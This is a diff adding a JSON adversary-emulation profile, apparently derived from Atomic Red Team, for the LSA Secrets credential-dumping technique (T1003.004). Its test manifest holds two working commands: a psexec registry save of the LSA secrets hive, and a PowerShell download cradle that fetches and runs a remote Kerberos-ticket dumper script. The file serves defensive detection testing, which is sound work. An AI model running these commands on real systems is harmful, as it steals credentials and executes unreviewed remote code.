@@ -1,0 +1,32 @@
+{
+  "profile_id": "profile_t1003_004",
+  "name": "T1003.004: OS Credential Dumping: LSA Secrets",
+  "tactical_phase": "Credential Access",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1003.004.",
+  "technique_ids": [
+    "T1003.004"
+  ],
+  "chain_sequence": [
+    1,
+    2
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1003.004",
+      "technique_name": "OS Credential Dumping: LSA Secrets",
+      "name": "Dumping LSA Secrets",
+      "auto_generated_guid": "55295ab0-a703-433b-9ca4-ae13807de12f",
+      "executor": "command_prompt",
+      "command": "\"#{psexec_exe}\" -accepteula -s reg save HKLM\\security\\policy\\secrets %temp%\\secrets /y\n"
+    },
+    {
+      "technique_id": "T1003.004",
+      "technique_name": "OS Credential Dumping: LSA Secrets",
+      "name": "Dump Kerberos Tickets from LSA using dumper.ps1",
+      "auto_generated_guid": "2dfa3bff-9a27-46db-ab75-7faefdaca732",
+      "executor": "powershell",
+      "command": "Invoke-Expression (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/MzHmO/PowershellKerberos/beed52acda37fc531ef0cb4df3fc2eb63a74bbb8/dumper.ps1')  \n"
+    }
+  ]
+}
